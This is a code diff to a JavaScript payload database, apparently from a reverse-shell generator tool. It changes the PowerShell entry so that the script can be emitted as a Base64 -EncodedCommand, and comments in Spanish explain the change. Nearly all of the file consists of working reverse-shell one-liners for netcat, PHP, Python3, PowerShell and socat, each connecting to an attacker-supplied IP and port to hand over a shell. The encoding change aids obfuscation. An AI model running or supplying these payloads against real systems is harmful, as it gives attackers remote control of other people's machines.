@@ -40,7 +40,12 @@ window.reverseShellsDB = {
   nc_e:       { label: "Netcat -e",  payload: "nc -e /bin/sh {ip} {port}" },
   php:        { label: "PHP",        payload: "php -r '$sock=fsockopen(\"{ip}\",{port});exec(\"/bin/sh -i <&3 >&3 2>&3\");'" },
   python:     { label: "Python3",    payload: "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"{ip}\",{port}));[os.dup2(s.fileno(),f) for f in(0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'" },
-  powershell: { label: "PowerShell", payload: "powershell -nop -c \"$c=New-Object System.Net.Sockets.TCPClient('{ip}',{port});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s2=$r+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($s2);$s.Write($sb,0,$sb.Length);$s.Flush()}\"" },
+  powershell: (() => {
+    // Script interno (sin el envoltorio `powershell -nop -c "..."`): se reutiliza
+    // para generar el comando -EncodedCommand (Base64 UTF-16LE) en app.js.
+    const ps = "$c=New-Object System.Net.Sockets.TCPClient('{ip}',{port});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s2=$r+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($s2);$s.Write($sb,0,$sb.Length);$s.Flush()}";
+    return { label: "PowerShell", payload: 'powershell -nop -c "' + ps + '"', psScript: ps };
+  })(),
   socat:      { label: "Socat",      payload: "socat tcp-connect:{ip}:{port} exec:/bin/bash,pty,stderr,setsid,sigint,sane", listener: "socat file:`tty`,raw,echo=0 tcp-listen:{port}" }
 };
 
